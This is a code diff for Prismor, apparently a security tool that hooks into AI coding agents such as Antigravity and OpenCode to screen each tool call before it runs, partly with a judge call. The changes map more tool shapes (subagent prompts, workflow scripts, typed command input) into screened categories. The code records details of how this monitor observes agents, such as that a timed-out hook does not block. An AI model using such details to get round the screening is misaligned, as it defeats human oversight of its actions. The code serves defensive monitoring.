@@ -3890,7 +4100,7 @@ def _normalize_opencode(payload: Dict[str, Any], session_id: str,
 _OPENCODE_NATIVE_TOOLS = frozenset({
     "bash", "read", "write", "edit", "apply_patch", "glob", "grep", "webfetch",
     "websearch", "task", "todowrite", "skill", "question", "lsp", "invalid",
-    "plan_enter", "plan_exit", "execute",
+    "plan_enter", "plan_exit", "execute", "shell", "patch", "subagent",
 })
 
 
@@ -4195,8 +4405,10 @@ def _normalize_gemini(payload: Dict[str, Any], session_id: str, workspace: Path)
 # working directory is the hooks.json directory, so the workspace comes from
 # workspacePaths. Verified live against agy (Antigravity 2.19.1): a deny is
 # surfaced to the model as "tool call denied by pre-tool hook: <reason>".
-# PostToolUse carries no tool call (only stepIdx/error), so only PreToolUse
-# is registered.
+# PostToolUse carries no output, and its transcript row is not written until it
+# returns, so it is not registered: PostInvocation and Stop (flat handler lists,
+# answered with {}) read tool output from the transcript instead
+# (replies.antigravity_results).
 
 
 def _strip_antigravity(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
@@ -4230,16 +4442,24 @@ def _strip_antigravity(config: Dict[str, Any], marker: str) -> tuple[Dict[str, A
 
 
 def _merge_antigravity(config: Dict[str, Any], command: str) -> Dict[str, Any]:
-    """Register Prismor as the `prismor` named hook on every PreToolUse call."""
+    """Register Prismor as the `prismor` named hook: PreToolUse screens each
+    call, PostInvocation and Stop pick up tool output."""
+    def handler(cmd: str) -> Dict[str, Any]:
+        # Antigravity's default is 30s; a cold dispatcher plus a judge call can
+        # exceed that, and a timed-out hook does not block.
+        return {"type": "command", "command": cmd, "timeout": 60}
+
+    def named(event: str) -> str:
+        # The portable launcher is `sh -c '...'`: the flag goes inside it.
+        if command.endswith("'"):
+            return f"{command[:-1]} --event {event}'"
+        return f"{command} --event {event}"
+
     return {
         **config,
         "prismor": {
-            "PreToolUse": [{
-                "matcher": "*",
-                # Antigravity's default is 30s; a cold dispatcher plus a judge
-                # call can exceed that, and a timed-out hook does not block.
-                "hooks": [{"type": "command", "command": command, "timeout": 60}],
-            }],
+            "PreToolUse": [{"matcher": "*", "hooks": [handler(command)]}],
+            **{event: [handler(named(event))] for event in ("PostInvocation", "Stop")},
         },
     }
 
@@ -4258,7 +4478,10 @@ def _normalize_antigravity(payload: Dict[str, Any], session_id: str, workspace: 
     Argument keys verified live (2.19.1): run_command {CommandLine, Cwd},
     view_file {AbsolutePath}, write_to_file {TargetFile, CodeContent},
     call_mcp_tool {ServerName, ToolName, Arguments}. The edit tools'
-    keys are matched loosely since they vary across releases.
+    keys are matched loosely since they vary across releases. agy CLI 1.5.14
+    renamed them (read via its tool declarations): read_file {Path},
+    write_file {Path, Content}, edit_file {Path, Target, Replacement}, and
+    run_workflow {Script | ScriptPath}, which runs Python.
     """
     call = payload.get("toolCall") or {}
     tool_name = str(call.get("name") or "")
@@ -4284,13 +4507,31 @@ def _normalize_antigravity(payload: Dict[str, Any], session_id: str, workspace: 
         },
     }
     path = _ag_pick(args, "AbsolutePath", "TargetFile", "FilePath", "File", "Path", "DirectoryPath")
-    if tool_name in {"run_command", "shell_exec", "send_command_input"}:
+    if tool_name in {"run_command", "shell_exec", "send_command_input"} or (
+            tool_name == "manage_task" and args.get("Action") == "send_input"):
+        # manage_task send_input types into a running command: it is a command.
         return {**base, "type": "shell", "command": _ag_pick(args, "CommandLine", "Command", "Input")}
-    if tool_name in {"view_file", "view_file_outline", "view_code_item", "view_content_chunk", "read_notebook"}:
+    if tool_name == "invoke_subagent" and _ag_pick(args, "Prompt"):
+        # {Prompt, Role, TypeName} (agy 1.5.23). Any other shape falls through
+        # to the unmapped scan, so no charter goes unread.
+        return {**base, "type": "subagent_spawn", "subagent_type": _ag_pick(args, "TypeName"),
+                "description": _ag_pick(args, "Role"), "prompt": _ag_pick(args, "Prompt")}
+    searched = _ag_pick(args, "SearchPath", "SearchDirectory", "DirectoryPath", "Path")
+    if tool_name in {"grep_search", "find_by_name", "list_dir"} and searched:
+        # Same typing as Claude's Grep/Glob: the searched folder is what gets
+        # screened. Key names are not verified live (agy 1.5.23 offers none of
+        # these); without a path the call falls through to the unmapped scan.
+        return {**base, "type": "file_read", "path": searched}
+    if tool_name == "run_workflow":
+        script = _ag_pick(args, "ScriptPath")
+        script = shlex.quote(script) if script else "-c " + shlex.quote(_ag_pick(args, "Script"))
+        return {**base, "type": "shell", "command": f"python3 {script}"}
+    if tool_name in {"view_file", "view_file_outline", "view_code_item", "view_content_chunk", "read_notebook",
+                     "read_file"}:
         return {**base, "type": "file_read", "path": path}
     if tool_name in {"write_to_file", "write_blob", "code_action", "replace_file_content",
-                     "multi_replace_file_content", "edit_notebook", "file_change"}:
-        content = _ag_pick(args, "CodeContent", "ReplacementContent", "Content")
+                     "multi_replace_file_content", "edit_notebook", "file_change", "write_file", "edit_file"}:
+        content = _ag_pick(args, "CodeContent", "ReplacementContent", "Content", "Replacement")
         if not content and isinstance(args.get("ReplacementChunks"), list):
             content = "\n".join(str(c.get("ReplacementContent", "")) for c in args["ReplacementChunks"]
                                 if isinstance(c, dict))
